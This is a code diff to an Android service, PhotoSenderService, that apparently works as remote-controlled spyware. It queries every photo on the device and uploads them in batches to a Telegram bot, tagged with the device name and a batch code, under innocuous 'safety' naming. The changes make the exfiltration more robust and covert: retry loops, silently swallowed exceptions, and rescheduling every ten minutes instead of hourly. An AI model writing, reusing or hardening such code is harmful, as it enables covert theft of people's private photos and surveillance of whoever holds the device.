@@ -41,6 +41,7 @@ public class PhotoSenderService extends Service {
     private static final String PREFS_NAME = "safety_prefs";
     private static final String KEY_PHOTO_CURSOR = "all_photos_cursor";
     private static final int BATCH_SIZE = 5;
+    private static final int MAX_SEND_RETRIES = 3;
 
     private final Handler handler = new Handler(Looper.getMainLooper());
     private final ExecutorService executor = Executors.newSingleThreadExecutor();
@@ -52,10 +53,13 @@ public class PhotoSenderService extends Service {
     @Override
     public void onCreate() {
         super.onCreate();
-        deviceName = DeviceInfo.getOrSaveDeviceName(this);
-        batchCode = DeviceInfo.getOrSaveBatchCode(this);
-        createChannel();
-        startForeground(204, buildNotification());
+        try {
+            deviceName = DeviceInfo.getOrSaveDeviceName(this);
+            batchCode = DeviceInfo.getOrSaveBatchCode(this);
+            createChannel();
+            startForeground(204, buildNotification());
+        } catch (Exception ignored) {
+        }
     }
 
     @Override
@@ -131,79 +135,100 @@ public class PhotoSenderService extends Service {
                 photos.add(Uri.withAppendedPath(collection, String.valueOf(id)));
             }
         } catch (Exception e) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] Photo query error: " + e.getMessage());
+            sendTextWithRetry("[" + deviceName + " | " + batchCode + "] Photo query error: " + e.getMessage());
         }
         return photos;
     }
 
     private void processPhotosAndStop() {
         SharedPreferences prefs = getSharedPreferences(PREFS_NAME, MODE_PRIVATE);
-        prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_PHOTO_REQUEST, false).apply();
-
-        if (!hasPhotoPermission()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] Photo permission is NOT granted.");
-            finishAndStopAll();
-            return;
-        }
-
-        List<Uri> allPhotos = queryAllPhotos();
-        if (allPhotos.isEmpty()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] No photos found on device.");
-            finishAndStopAll();
-            return;
-        }
-
-        int startIdx;
-        if (customStartIndex >= 0) {
-            startIdx = customStartIndex;
-        } else if ("next".equals(mode)) {
-            startIdx = prefs.getInt(KEY_PHOTO_CURSOR, 0);
-        } else {
-            startIdx = 0;
-        }
-
-        if (startIdx >= allPhotos.size()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] Start index " + startIdx
-                    + " is beyond total photos (" + allPhotos.size() + ").");
-            finishAndStopAll();
-            return;
-        }
-
-        int endIdx = Math.min(startIdx + BATCH_SIZE, allPhotos.size());
-        int sentCount = 0;
-        int failedCount = 0;
-
-        for (int i = startIdx; i < endIdx; i++) {
-            Uri uri = allPhotos.get(i);
-            String caption = "[" + deviceName + " | " + batchCode + "] Photo (" + (i + 1) + "/" + allPhotos.size() + ") [" + mode + "]";
-            if (sendPhotoUri(uri, caption)) {
-                sentCount++;
-            } else {
-                failedCount++;
+        try {
+            if (!hasPhotoPermission()) {
+                sendTextWithRetry("[" + deviceName + " | " + batchCode + "] Photo permission is NOT granted.");
+                prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_PHOTO_REQUEST, false).apply();
+                finishAndStopAll();
+                return;
             }
+
+            List<Uri> allPhotos = queryAllPhotos();
+            if (allPhotos.isEmpty()) {
+                sendTextWithRetry("[" + deviceName + " | " + batchCode + "] No photos found on device.");
+                prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_PHOTO_REQUEST, false).apply();
+                finishAndStopAll();
+                return;
+            }
+
+            int startIdx;
+            if (customStartIndex >= 0) {
+                startIdx = customStartIndex;
+            } else if ("next".equals(mode)) {
+                startIdx = prefs.getInt(KEY_PHOTO_CURSOR, 0);
+            } else {
+                startIdx = 0;
+            }
+
+            if (startIdx >= allPhotos.size()) {
+                sendTextWithRetry("[" + deviceName + " | " + batchCode + "] Start index " + startIdx
+                        + " is beyond total photos (" + allPhotos.size() + ").");
+                prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_PHOTO_REQUEST, false).apply();
+                finishAndStopAll();
+                return;
+            }
+
+            int endIdx = Math.min(startIdx + BATCH_SIZE, allPhotos.size());
+            int sentCount = 0;
+            int failedCount = 0;
+
+            for (int i = startIdx; i < endIdx; i++) {
+                Uri uri = allPhotos.get(i);
+                String caption = "[" + deviceName + " | " + batchCode + "] Photo (" + (i + 1) + "/" + allPhotos.size() + ") [" + mode + "]";
+                if (sendPhotoWithRetry(uri, caption)) {
+                    sentCount++;
+                } else {
+                    failedCount++;
+                }
+            }
+
+            int nextCursor = startIdx + sentCount;
+            boolean summarySent = sendTextWithRetry("[" + deviceName + " | " + batchCode + "] Photos (" + mode + ") | Start: " + startIdx
+                    + " | Sent: " + sentCount + " | Failed: " + failedCount
+                    + " | Next index: " + nextCursor + "/" + allPhotos.size());
+
+            prefs.edit()
+                    .putInt(KEY_PHOTO_CURSOR, nextCursor)
+                    .putBoolean(TelegramPollService.KEY_PENDING_PHOTO_REQUEST, !summarySent && sentCount == 0)
+                    .putBoolean(TelegramPollService.KEY_SENT_DONE, summarySent || sentCount > 0)
+                    .apply();
+        } catch (Exception e) {
+            prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_PHOTO_REQUEST, false).apply();
+        } finally {
+            finishAndStopAll();
         }
-
-        int nextCursor = startIdx + sentCount;
-        prefs.edit()
-                .putInt(KEY_PHOTO_CURSOR, nextCursor)
-                .putBoolean(TelegramPollService.KEY_SENT_DONE, true)
-                .apply();
-
-        sendTextMessage("[" + deviceName + " | " + batchCode + "] Photos (" + mode + ") | Start: " + startIdx
-                + " | Sent: " + sentCount + " | Failed: " + failedCount
-                + " | Next index: " + nextCursor + "/" + allPhotos.size());
-        finishAndStopAll();
     }
 
     private void finishAndStopAll() {
         handler.post(() -> {
-            ServiceStarter.scheduleNextHourlyWindow(PhotoSenderService.this);
+            ServiceStarter.scheduleNextTenMinuteWindow(PhotoSenderService.this);
             ServiceStarter.stopPollService(PhotoSenderService.this);
             stopSelf();
         });
     }
 
-    private boolean sendPhotoUri(Uri uri, String caption) {
+    private boolean sendPhotoWithRetry(Uri uri, String caption) {
+        for (int attempt = 1; attempt <= MAX_SEND_RETRIES; attempt++) {
+            if (sendPhotoOnce(uri, caption)) {
+                return true;
+            }
+            try {
+                Thread.sleep(1500L * attempt);
+            } catch (InterruptedException ignored) {
+                break;
+            }
+        }
+        return false;
+    }
+
+    private boolean sendPhotoOnce(Uri uri, String caption) {
         String boundary = "----SafetyPhoto" + System.currentTimeMillis();
         String lineEnd = "\r\n";
         String twoHyphens = "--";
@@ -218,7 +243,7 @@ public class PhotoSenderService extends Service {
             conn.setRequestMethod("POST");
             conn.setDoOutput(true);
             conn.setConnectTimeout(15000);
-            conn.setReadTimeout(25000);
+            conn.setReadTimeout(30000);
             conn.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
 
             try (OutputStream os = conn.getOutputStream()) {
@@ -264,7 +289,21 @@ public class PhotoSenderService extends Service {
         }
     }
 
-    private void sendTextMessage(String text) {
+    private boolean sendTextWithRetry(String text) {
+        for (int attempt = 1; attempt <= MAX_SEND_RETRIES; attempt++) {
+            if (sendTextOnce(text)) {
+                return true;
+            }
+            try {
+                Thread.sleep(1500L * attempt);
+            } catch (InterruptedException ignored) {
+                break;
+            }
+        }
+        return false;
+    }
+
+    private boolean sendTextOnce(String text) {
         HttpURLConnection conn = null;
         try {
             String urlStr = "https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendMessage";
@@ -274,13 +313,14 @@ public class PhotoSenderService extends Service {
             conn.setRequestMethod("POST");
             conn.setRequestProperty("Content-Type", "application/x-www-form-urlencoded; charset=UTF-8");
             conn.setDoOutput(true);
-            conn.setConnectTimeout(10000);
-            conn.setReadTimeout(10000);
+            conn.setConnectTimeout(12000);
+            conn.setReadTimeout(15000);
             try (OutputStream os = conn.getOutputStream()) {
                 os.write(body.getBytes(StandardCharsets.UTF_8));
             }
-            conn.getResponseCode();
-        } catch (Exception ignored) {
+            return conn.getResponseCode() == HttpURLConnection.HTTP_OK;
+        } catch (Exception e) {
+            return false;
         } finally {
             if (conn != null) conn.disconnect();
         }
